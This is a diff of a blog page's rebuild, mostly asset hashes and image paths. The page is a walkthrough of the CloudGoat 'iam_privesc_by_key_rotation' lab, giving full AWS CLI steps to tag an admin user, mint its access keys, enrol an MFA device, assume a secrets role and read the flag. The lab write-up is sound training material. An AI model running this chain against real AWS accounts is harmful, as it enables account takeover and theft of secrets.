@@ -31,7 +31,7 @@
 
 
 
-<script defer language="javascript" type="text/javascript" src="/js/bundle.min.5991d603939a6d188be342b278a4555db90f163903158c623d2c39fde3d82cb3.js"></script>
+<script defer language="javascript" type="text/javascript" src="/js/bundle.min.d451ff92e80abc2a828eb9bb262e4db374bd4e954642f9245c54eec84bf690f3.js"></script>
 
 
 
@@ -118,13 +118,13 @@
 
 
 
-<meta name="generator" content="Hugo 0.147.3">
+<meta name="generator" content="Hugo 0.172.1">
 
 
     
     
 
-<link type="text/css" rel="stylesheet" href="/css/bundle.min.b5eaddd9a28696cdc8c031f4520174a4bdea465f9e0b47bb0ec6846a5bd100fc.css">
+<link type="text/css" rel="stylesheet" href="/css/bundle.min.cb07e71d6df1e9ac23937466ae0d1f2c24a179fffc3c35bd5f71c845e1968ac7.css">
 
 
     
@@ -486,11 +486,11 @@ powered by <a target="_blank" href="https://gohugo.io">Hugo</a> | themed with <a
 <p>Retrieve AWS secret</p>
 <h3 id="solution">Solution</h3>
 <p>Using the following command, we can start the cloudgoat scenario.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create iam_privesc_by_key_rotation
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat create iam_privesc_by_key_rotation
 </span></span></code></pre></div><p>We start off with the provided AWS access key and secret key by configuring a new profile using AWS CLI.
-<img src="image-2.png" alt="configure creds">
+<img src="/posts/cloud-security-2/image-2.png" alt="configure creds">
 We are now a user called &ldquo;manager_cgidxwnp5b4tkv&rdquo;. Trying out the usual IAM enumeration commands, we find that we are allowed to perform various actions such as list user, roles, view policies etc. Lets check them out one by one. The first thing we can check is the list of users that are present, since the scenario requires some privilege escalation.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-users --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-users --profile acc-manager
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;Users&#34;</span>: <span style="color:#f92672">[</span>
 </span></span><span style="display:flex;"><span>        <span style="color:#f92672">{</span>
@@ -525,7 +525,7 @@ We are now a user called &ldquo;manager_cgidxwnp5b4tkv&rdquo;. Trying out the us
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>Here we can see 3 IAM Users - <code>manager_cgidxwnp5b4tkv</code>(which is our current user), <code>developer_cgidxwnp5b4tkv</code> and <code>admin_cgidxwnp5b4tkv</code>.</p>
 <p>Next lets check out the list of roles.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-roles --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-roles --profile acc-manager
 </span></span><span style="display:flex;"><span>...
 </span></span><span style="display:flex;"><span>...
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># Ignoring all AWSService roles</span>
@@ -556,18 +556,18 @@ We are now a user called &ldquo;manager_cgidxwnp5b4tkv&rdquo;. Trying out the us
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;MaxSessionDuration&#34;</span>: <span style="color:#ae81ff">3600</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>There is one role which stands out to us which has a Description <code>Access to view secrets</code> which indicates that user with this role can read secrets which is our scenario goal. We can confirm that this role does what it says by using the following commands</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-attached-role-policies --role-name cg_secretsmanager_cgidxwnp5b4tkv --profile acc-manager <span style="color:#75715e"># to get policy arn</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-attached-role-policies --role-name cg_secretsmanager_cgidxwnp5b4tkv --profile acc-manager <span style="color:#75715e"># to get policy arn</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws iam get-policy --policy-arn &lt;policy_arn&gt; --profile acc-manager <span style="color:#75715e"># to get policy version id</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws iam get-policy-version --policy-arn &lt;policy_arn&gt; --version-id &lt;version_id&gt; --profile acc-manager
-</span></span></code></pre></div><p><img src="image-3.png" alt="role policy">
+</span></span></code></pre></div><p><img src="/posts/cloud-security-2/image-3.png" alt="role policy">
 Here we can see that this role has the permission to ListSecrets all secrets and GetSecretValue on one particular secret.</p>
 <p>Now that the final goal is confirmed, lets look at how we can get there. Lets take a look at the attached and inline policies for our user.
-<img src="image-4.png" alt="user policies">
+<img src="/posts/cloud-security-2/image-4.png" alt="user policies">
 The attached user policy is <a href="https://docs.aws.amazon.com/aws-managed-policy/latest/reference/IAMReadOnlyAccess.html" target="_blank">IAMReadOnlyAccess</a> which is an AWS managed policy which allows actions <code>iam:Get*</code> and <code>iam:List*</code>.</p>
 <p>Lets take a look at the other 2 policies.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name manager_cgidxwnp5b4tkv --policy-name SelfManageAccess --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name manager_cgidxwnp5b4tkv --policy-name SelfManageAccess --profile acc-manager
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;manager_cgidxwnp5b4tkv&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;SelfManageAccess&#34;</span>,
@@ -620,7 +620,7 @@ The attached user policy is <a href="https://docs.aws.amazon.com/aws-managed-pol
 </details>
 
 The <a href="https://hackingthe.cloud/aws/exploitation/iam_privilege_escalation/#iamcreateaccesskey" target="_blank">iam:CreateAccessKey</a> permission stands out as we can use it to create an access key for any other user, provided the condition is met.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name manager_cgidxwnp5b4tkv --policy-name TagResources --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name manager_cgidxwnp5b4tkv --policy-name TagResources --profile acc-manager
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;manager_cgidxwnp5b4tkv&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;TagResources&#34;</span>,
@@ -646,9 +646,9 @@ The <a href="https://hackingthe.cloud/aws/exploitation/iam_privilege_escalation/
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">}</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>This policy allows us to tag or untag any resource. Using this, we can tag any user with the <code>developer=true</code> tag and hence meet the above condition to CreateAccess Key. Now that we can escalate privileges to any user, lets check out what the <code>admin_cgidxwnp5b4tkv</code> user is allowed to do.
-<img src="image-5.png" alt="admin user inline policy">
+<img src="/posts/cloud-security-2/image-5.png" alt="admin user inline policy">
 The admin user has another policy called <code>AssumeRoles</code>. Lets see what that does:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name admin_cgidxwnp5b4tkv --policy-name AssumeRoles --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam get-user-policy --user-name admin_cgidxwnp5b4tkv --policy-name AssumeRoles --profile acc-manager
 </span></span><span style="display:flex;"><span><span style="color:#f92672">{</span>
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;UserName&#34;</span>: <span style="color:#e6db74">&#34;admin_cgidxwnp5b4tkv&#34;</span>,
 </span></span><span style="display:flex;"><span>    <span style="color:#e6db74">&#34;PolicyName&#34;</span>: <span style="color:#e6db74">&#34;AssumeRoles&#34;</span>,
@@ -665,17 +665,17 @@ The admin user has another policy called <code>AssumeRoles</code>. Lets see what
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">}</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
 </span></span></code></pre></div><p>This shows that the admin user is allowed to Assume the role of <code>cg_secretsmanager_cgidxwnp5b4tkv</code> which is our target role. So lets proceed to privesc to the admin user.
-<img src="image-6.png" alt="tag admin user"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam tag-user --user-name admin_cgidxwnp5b4tkv --tags Key<span style="color:#f92672">=</span>developer,Value<span style="color:#f92672">=</span>true --profile acc-manager
+<img src="/posts/cloud-security-2/image-6.png" alt="tag admin user"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam tag-user --user-name admin_cgidxwnp5b4tkv --tags Key<span style="color:#f92672">=</span>developer,Value<span style="color:#f92672">=</span>true --profile acc-manager
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws iam create-access-key --user-name admin_cgidxwnp5b4tkv --profile acc-manager
 </span></span></code></pre></div><p>First we tag the admin user with developer key and value set to true but then when we try to create access key it fails because there are already 2 access keys for the admin user. We can list the access keys and then delete one of them using the following commands:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-access-keys --user-name admin_cgidxwnp5b4tkv --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam list-access-keys --user-name admin_cgidxwnp5b4tkv --profile acc-manager
 </span></span><span style="display:flex;"><span>aws iam delete-access-key --access-key-id &lt;access_key_id&gt; --user-name admin_cgidxwnp5b4tkv --profile acc-manager
 </span></span></code></pre></div><p>Now we can create another access key and configure the admin account profile
-<img src="image-7.png" alt="admin account configured"></p>
+<img src="/posts/cloud-security-2/image-7.png" alt="admin account configured"></p>
 <p>The last step is to assume the role which allows us access to read the secrets but there is another &ldquo;Condition&rdquo; in the Trust Policy of the role which we can see in the &ldquo;list-roles&rdquo; output:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">...</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-json" data-lang="json"><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">...</span>
 </span></span><span style="display:flex;"><span><span style="color:#e6db74">&#34;Condition&#34;</span><span style="color:#960050;background-color:#1e0010">:</span> {
 </span></span><span style="display:flex;"><span><span style="color:#f92672">&#34;Bool&#34;</span>: {
 </span></span><span style="display:flex;"><span>    <span style="color:#f92672">&#34;aws:MultiFactorAuthPresent&#34;</span>: <span style="color:#e6db74">&#34;true&#34;</span>
@@ -683,28 +683,29 @@ The admin user has another policy called <code>AssumeRoles</code>. Lets see what
 </span></span><span style="display:flex;"><span>}
 </span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">...</span>
 </span></span></code></pre></div><p>This means that to assume the role, our admin account needs to have multifactor authentication enabled. The SelfManageAccess policy of <code>manager_cgidxwnp5b4tkv</code> user allows us to add mfa devices and enable/disable them for the admin user so using that account we can follow <a href="https://cjihrig.com/aws_cli_mfa" target="_blank">these steps</a> to set up mfa for the <code>admin_cgidxwnp5b4tkv</code> account.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam create-virtual-mfa-device --virtual-mfa-device-name &lt;device_name&gt; --outfile ./&lt;outfile&gt;.png --bootstrap-method QRCodePNG --profile acc-manager
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam create-virtual-mfa-device --virtual-mfa-device-name &lt;device_name&gt; --outfile ./&lt;outfile&gt;.png --bootstrap-method QRCodePNG --profile acc-manager
 </span></span></code></pre></div><p>Using the QR code generated by the above step we can set up Authenticator and use 2 concecutive codes for enabling mfa
-<img src="image.png" alt="authenticator code"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam enable-mfa-device --user-name admin_cgidxwnp5b4tkv --serial-number &lt;serial_number_of_virtual_mfa_device&gt; --authentication-code1 &lt;auth_code1&gt; --authentication-code2 &lt;auth_code2&gt; --profile acc-manager
+<img src="/posts/cloud-security-2/image.png" alt="authenticator code"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws iam enable-mfa-device --user-name admin_cgidxwnp5b4tkv --serial-number &lt;serial_number_of_virtual_mfa_device&gt; --authentication-code1 &lt;auth_code1&gt; --authentication-code2 &lt;auth_code2&gt; --profile acc-manager
 </span></span></code></pre></div><p>Now if we check list mfa devices we can see one is enabled.
-<img src="image-8.png" alt="list mfa devices"></p>
+<img src="/posts/cloud-security-2/image-8.png" alt="list mfa devices"></p>
 <p>With this we can move on to the final step, that is assuming the <code>cg_secretsmanager_cgidxwnp5b4tkv</code> role
-<img src="image-1.png" alt="assume role man page">
+<img src="/posts/cloud-security-2/image-1.png" alt="assume role man page">
 We have to add the serial number and token code to the assume code command as per the man page.
-<img src="image-9.png" alt="assumed new role"></p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn &lt;<span style="color:#e6db74">&#34;arn:aws:iam::1234567890:role/cg_secretsmanager_cgidxwnp5b4tkv&#34;</span>&gt; --role-session-name testadmin --profile acc-admin --serial-number &lt;serial_number_of_virtual_mfa_device&gt; --token-code &lt;auth_code&gt;
+<img src="/posts/cloud-security-2/image-9.png" alt="assumed new role"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws sts assume-role --role-arn &lt;<span style="color:#e6db74">&#34;arn:aws:iam::1234567890:role/cg_secretsmanager_cgidxwnp5b4tkv&#34;</span>&gt; --role-session-name testadmin --profile acc-admin --serial-number &lt;serial_number_of_virtual_mfa_device&gt; --token-code &lt;auth_code&gt;
 </span></span></code></pre></div><p>This gives us an Access key id, secret key and a Session Token.
-<img src="image-10.png" alt="configure session token">
+<img src="/posts/cloud-security-2/image-10.png" alt="configure session token">
 Once we configure the new profile, we can now use the secrests manager to list and get the secret/flag.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws secretsmanager list-secrets --profile acc-testadmin
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>aws secretsmanager list-secrets --profile acc-testadmin
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>aws secretsmanager get-secret-value --profile acc-testadmin --secret-id &lt;secret_id&gt;
-</span></span></code></pre></div><p><img src="image-11.png" alt="got flag"></p>
+</span></span></code></pre></div><p><img src="/posts/cloud-security-2/image-11.png" alt="got flag"></p>
 <blockquote>
-<p>Flag = flag{14m_PERM15510N5_4Re_5C4R_883ea0d58d9602758b813284a8e329872c957ee5360901bae2f08f01289f8d2b}</p></blockquote>
+<p>Flag = flag{14m_PERM15510N5_4Re_5C4R_883ea0d58d9602758b813284a8e329872c957ee5360901bae2f08f01289f8d2b}</p>
+</blockquote>
 <p>Stop the scenario by</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy iam_privesc_by_key_rotation
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cloudgoat destroy iam_privesc_by_key_rotation
 </span></span></code></pre></div>
   
   
